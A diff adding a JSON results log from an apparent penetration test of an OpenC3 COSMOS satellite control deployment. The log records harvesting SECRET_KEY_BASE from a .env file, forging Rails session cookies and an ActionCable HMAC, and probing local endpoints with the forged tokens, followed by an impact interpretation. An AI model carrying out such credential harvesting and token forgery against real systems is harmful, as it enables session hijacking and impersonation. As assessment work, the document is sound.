@@ -1,0 +1,109 @@
+{
+  "poc_id": "POC-10",
+  "finding_id": "C-13",
+  "name": "SECRET_KEY_BASE forgery",
+  "mitre": [
+    "T1552.001",
+    "T1550.004",
+    "T1606.001"
+  ],
+  "sparta": [
+    "REC-0003",
+    "IA-0007"
+  ],
+  "started": "2026-04-23T10:21:55.243511",
+  "sources": {
+    "env_file": {
+      "path": "/home/hostlocal/satellite/cosmos-project/.env",
+      "value_prefix": "bdb4300d",
+      "value_suffix": "b874b96a",
+      "len": 128,
+      "entropy_bits": 256
+    },
+    "docker_inspect": {}
+  },
+  "sources_distinct_values": 1,
+  "phase_b": {
+    "signed_cookie_sample": "eyJfcmFpbHMiOiB7Im1lc3NhZ2UiOiAiZXlKMWMyVnlYMmxrSWpvZ01Td2dJbkIxY25CdmMyVWlPaUFpY21WelpYUmZjR0Z6YzNkdmNtUWlMQ0FpWlhod0lqb2dPVGs1T1RrNU9UazVPWDA9IiwgImV4cCI6IG51bGwsICJwdXIiOiAicmVzZXRfcGFzc3dvcmQifX0--409e84b8eace04489a88c3bedd4012e94261c627ba85ea34d017f033e1c9dd81",
+    "encrypted_cookie_sample": "a1hjZldSYjROT096ZVNoRXBuckwyNllRMmNibGN5RE5HUUtFRERzVi90L3FiYXRncWtvTUJ5QXBvM0lDazhsSHZTaEp4eXUyd2hUTXlzV3drMmNaNmk4ZXk4ZXd4aWNvMVpaZVE2a1ZlNWhvMGhqKytjdmh4VTJoN2p3enUyK3BoRk5aNHd0V3dHcG9mUmV3eVd4am9qaktMZlNSOW1sS21NRGxvSGs0MWxyWXVpSmRmdlljanZxeGFwbERmQlU9LS1OU0Q4ZVpjRGp6Z1krNVRNLS1qL3JqQk03bDFZNFlITVhMRTFGSmFBPT0=",
+    "cable_hmac_sample": {
+      "stream": "telemetry:DEFAULT:CFS:HEALTH_AND_STATUS",
+      "hmac": "f62de5bf3bf8be5d5f5e270522ec47345466284997acc89bab562d578a0a2ad0"
+    },
+    "kdf": "PBKDF2-HMAC-SHA256(1000)",
+    "salts_used": [
+      "signed cookie",
+      "authenticated encrypted cookie",
+      "signed global ids"
+    ]
+  },
+  "phase_c": [
+    {
+      "endpoint": "/",
+      "status": 200,
+      "len": 4734,
+      "content_type": "text/html"
+    },
+    {
+      "endpoint": "/openc3-api/plugins?scope=DEFAULT",
+      "status": 401,
+      "len": 48,
+      "content_type": "application/json; charset=utf-8"
+    },
+    {
+      "endpoint": "/openc3-api/targets?scope=DEFAULT",
+      "status": 401,
+      "len": 48,
+      "content_type": "application/json; charset=utf-8"
+    },
+    {
+      "endpoint": "/script-api/scripts",
+      "status": 401,
+      "len": 48,
+      "content_type": "application/json; charset=utf-8"
+    },
+    {
+      "endpoint": "/tools/admin/",
+      "status": 200,
+      "len": 4734,
+      "content_type": "text/html"
+    }
+  ],
+  "log": [
+    "[2026-04-23 10:21:55.243] POC-10 (C-13) — SECRET_KEY_BASE exposure + Rails token forgery",
+    "[2026-04-23 10:21:55.243] ================================================================",
+    "[2026-04-23 10:21:55.243] PHASE A — Harvest SECRET_KEY_BASE",
+    "[2026-04-23 10:21:55.243] ================================================================",
+    "[2026-04-23 10:21:55.243] [+] .env @ /home/hostlocal/satellite/cosmos-project/.env",
+    "[2026-04-23 10:21:55.243]     SECRET_KEY_BASE = bdb4300d...b874b96a (len=128)",
+    "[2026-04-23 10:21:55.289] [*] distinct values across sources: 1 (1 == key shared by every container)",
+    "[2026-04-23 10:21:55.289] \n================================================================",
+    "[2026-04-23 10:21:55.289] PHASE B — Derive Rails keys + forge tokens",
+    "[2026-04-23 10:21:55.289] ================================================================",
+    "[2026-04-23 10:21:55.289] [+] Forged Rails 7 signed-cookie token (salt='signed cookie'):",
+    "[2026-04-23 10:21:55.289]     eyJfcmFpbHMiOiB7Im1lc3NhZ2UiOiAiZXlKMWMyVnlYMmxrSWpvZ01Td2dJbkIxY25CdmMyVWlPaUFp... (len=265)",
+    "[2026-04-23 10:21:55.290] \n[+] Forged AES-256-GCM encrypted session cookie (salt='authenticated encrypted cookie'):",
+    "[2026-04-23 10:21:55.291]     a1hjZldSYjROT096ZVNoRXBuckwyNllRMmNibGN5RE5HUUtFRERzVi90L3FiYXRncWtvTUJ5QXBvM0lD... (len=316)",
+    "[2026-04-23 10:21:55.291] \n[+] ActionCable stream-id HMAC (signed_stream_name key):",
+    "[2026-04-23 10:21:55.291]     stream = telemetry:DEFAULT:CFS:HEALTH_AND_STATUS",
+    "[2026-04-23 10:21:55.291]     hmac   = f62de5bf3bf8be5d5f5e270522ec47345466284997acc89bab562d578a0a2ad0",
+    "[2026-04-23 10:21:55.291]     → anyone with SECRET_KEY_BASE can subscribe to any cable",
+    "[2026-04-23 10:21:55.291] \n================================================================",
+    "[2026-04-23 10:21:55.291] PHASE C — Probe http://127.0.0.1:2900 with forged cookies",
+    "[2026-04-23 10:21:55.291] ================================================================",
+    "[2026-04-23 10:21:55.299]   GET /                                                -> HTTP 200 (4734 B)",
+    "[2026-04-23 10:21:55.326]   GET /openc3-api/plugins?scope=DEFAULT                -> HTTP 401 (48 B)",
+    "[2026-04-23 10:21:55.335]   GET /openc3-api/targets?scope=DEFAULT                -> HTTP 401 (48 B)",
+    "[2026-04-23 10:21:55.349]   GET /script-api/scripts                              -> HTTP 401 (48 B)",
+    "[2026-04-23 10:21:55.353]   GET /tools/admin/                                    -> HTTP 200 (4734 B)",
+    "[2026-04-23 10:21:55.353] \n[interpretation]",
+    "[2026-04-23 10:21:55.353]   - OpenC3 Core auth = bearer(OPENC3_SERVICE_PASSWORD), NOT cookie.",
+    "[2026-04-23 10:21:55.353]     Cookie forgery alone won't bypass admin endpoints.",
+    "[2026-04-23 10:21:55.353]   - Cookie forgery DOES enable: CSRF token theft, password-reset",
+    "[2026-04-23 10:21:55.353]     link forgery, ActionCable stream hijack, any Rails signed URL.",
+    "[2026-04-23 10:21:55.353]   - In Enterprise (Keycloak + signed session cookies) impact rises",
+    "[2026-04-23 10:21:55.353]     to full user impersonation.",
+    "[2026-04-23 10:21:55.353] \n[RESULT] harvested=True  phase_b_ok=True  phase_c_probed=True"
+  ],
+  "success": true
+}
